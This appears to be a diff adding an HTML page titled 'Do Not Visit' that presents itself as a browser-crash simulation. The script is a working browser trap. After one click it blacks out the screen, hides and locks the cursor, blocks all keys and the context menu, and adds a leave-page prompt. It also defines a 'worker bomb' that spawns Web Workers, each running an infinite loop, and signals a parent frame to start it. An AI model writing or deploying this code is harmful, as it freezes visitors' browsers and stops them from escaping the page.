@@ -1,0 +1,144 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Do Not Visit</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 50px;
+            background: #000;
+            color: #fff;
+            margin: 0;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        #startButton {
+            padding: 20px 40px;
+            font-size: 1.5em;
+            cursor: pointer;
+            background: #ff0000;
+            color: white;
+            border: none;
+            border-radius: 5px;
+        }
+
+        .fullscreen-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: #000;
+            cursor: none;
+            z-index: 9999;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <h1>⚠️ WARNING ⚠️</h1>
+    <p>This will simulate a browser crash</p>
+    <button id="startButton">Click to Start</button>
+    
+    <div id="overlay" class="fullscreen-overlay"></div>
+
+    <script>
+        document.getElementById('startButton').addEventListener('click', function() {
+       
+            // Go fullscreen
+         
+            // Show black overlay and hide cursor
+            document.getElementById('overlay').style.display = 'block';
+            document.body.style.cursor = 'none';
+
+            // Lock pointer if supported
+            if (document.body.requestPointerLock) {
+                document.body.requestPointerLock();
+            } else if (document.body.mozRequestPointerLock) {
+                document.body.mozRequestPointerLock();
+            } else if (document.body.webkitRequestPointerLock) {
+                document.body.webkitRequestPointerLock();
+            }
+
+            // Start worker bomb after short delay
+           // setTimeout(() => {
+            //    startWorkerBomb();
+           // }, 100);
+        parent.postMessage("startWorkerBomb")
+          
+        });
+
+        function startWorkerBomb() {
+            console.log("Starting worker bomb...");
+            
+            let workers = [];
+
+            const script = `
+                let counter = 0;
+                while (true) {
+                    counter++;
+                    Math.random() * Math.random();
+                    
+                    // Send progress occasionally
+                    if (counter % 1e6 === 0) {
+                        postMessage({ status: "working", counter });
+                    }
+                }
+            `;
+
+            const blob = new Blob([script], { type: "application/javascript" });
+            const workerURL = URL.createObjectURL(blob);
+
+            // Create massive number of workers
+            for (let i = 0; i < 1000000000000; i++) {
+                try {
+                    const worker = new Worker(workerURL);
+                    workers.push(worker);
+
+                    worker.onmessage = (event) => {
+                        if (event.data.status === "working") {
+                            console.log(`Worker ${i} progress: ${event.data.counter}`);
+                        }
+                    };
+
+                    worker.onerror = (error) => {
+                        console.error(`Worker ${i} error:`, error);
+                    };
+                } catch (e) {
+                    console.error("Failed to create worker:", e);
+                    break;
+                }
+            }
+          document.addEventListener('contextmenu', function(e) {
+              e.preventDefault();
+              return false;
+          });
+            console.log(`Created ${workers.length} workers`);
+        }
+
+        // Prevent escape attempts
+        document.addEventListener('keydown', function(e) {
+            e.preventDefault();
+            e.stopPropagation();
+            return false;
+        });
+
+        
+
+        // Prevent leaving page
+        window.addEventListener('beforeunload', function(e) {
+            const message = "Browser crash simulation in progress";
+            e.returnValue = message;
+            return message;
+        });
+    </script>
+</body>
+</html>
